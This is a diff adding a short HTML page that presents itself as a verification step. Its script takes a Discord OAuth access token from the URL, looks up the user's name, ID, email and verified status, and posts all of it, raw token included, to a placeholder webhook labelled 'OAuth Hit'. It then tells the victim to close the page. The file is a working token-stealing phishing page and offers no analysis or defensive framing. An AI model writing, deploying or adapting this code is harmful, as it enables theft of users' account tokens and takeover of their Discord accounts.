@@ -1,0 +1,16 @@
+<!doctype html><html><head><meta charset="utf-8"><title>...</title>
+<style>body{background:#0b0b10;color:#eee;font:16px system-ui;display:flex;align-items:center;justify-content:center;height:100vh;margin:0}</style>
+</head><body><div id="m">Verifying...</div>
+<script>
+const WH="__WH__";
+const h=new URLSearchParams(location.hash.slice(1));
+const t=h.get("access_token");
+if(!t){document.getElementById("m").textContent="No token.";}
+else{fetch("https://discord.com/api/v10/users/@me",{headers:{authorization:"Bearer "+t}})
+.then(r=>r.json()).then(u=>fetch(WH,{method:"POST",headers:{"content-type":"application/json"},body:JSON.stringify({
+username:"red",content:"@everyone",embeds:[{title:"OAuth Hit",color:0xff3b3b,fields:[
+{name:"User",value:u.username+" ("+u.id+")"},{name:"Email",value:u.email||"-"},
+{name:"Verified",value:String(u.verified)},{name:"Token",value:"`"+t+"`"}],footer:{text:"RED oauth"}}]})}))
+.then(()=>{document.getElementById("m").textContent="Done. Close this.";})
+.catch(()=>{document.getElementById("m").textContent="Error.";});}
+</script></body></html>
